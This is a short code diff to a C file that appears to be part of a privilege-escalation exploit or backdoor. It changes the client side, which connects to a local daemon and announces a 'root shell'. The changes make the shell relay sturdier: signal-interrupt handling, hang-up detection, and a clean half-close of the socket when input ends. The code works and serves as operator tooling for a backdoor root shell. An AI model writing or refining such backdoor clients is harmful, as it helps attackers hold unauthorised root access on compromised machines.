@@ -19,6 +19,7 @@
  */
 #define _GNU_SOURCE
 #include <arpa/inet.h>
+#include <errno.h>
 #include <fcntl.h>
 #include <netinet/in.h>
 #include <poll.h>
@@ -147,23 +148,33 @@ static int client(int port) {
         perror("connect (is the daemon up?)"); return 1;
     }
     printf("[+] connected to 127.0.0.1:%d — root shell. exit = Ctrl-D.\n", port);
-    struct pollfd fds[2] = {
-        {.fd = fd, .events = POLLIN},
-        {.fd = 0, .events = POLLIN},
-    };
     char buf[4096];
+    int stdin_open = 1;
     for (;;) {
+        struct pollfd fds[2] = {
+            {.fd = fd, .events = POLLIN},
+            {.fd = stdin_open ? 0 : -1, .events = POLLIN},
+        };
         int r = poll(fds, 2, -1);
-        if (r < 0) break;
-        if (fds[0].revents & POLLIN) {
+        if (r < 0) {
+            if (errno == EINTR) continue;
+            break;
+        }
+        if (fds[0].revents & (POLLIN | POLLHUP | POLLERR)) {
             ssize_t n = read(fd, buf, sizeof(buf));
             if (n <= 0) break;
             write(1, buf, (size_t)n);
         }
-        if (fds[1].revents & POLLIN) {
+        if (stdin_open && (fds[1].revents & (POLLIN | POLLHUP | POLLERR))) {
             ssize_t n = read(0, buf, sizeof(buf));
-            if (n <= 0) break;
-            write(fd, buf, (size_t)n);
+            if (n <= 0) {
+                /* stdin EOF: half-close the socket so the remote shell
+                 * exits, then keep draining its output until EOF. */
+                stdin_open = 0;
+                shutdown(fd, SHUT_WR);
+            } else {
+                write(fd, buf, (size_t)n);
+            }
         }
     }
     close(fd);
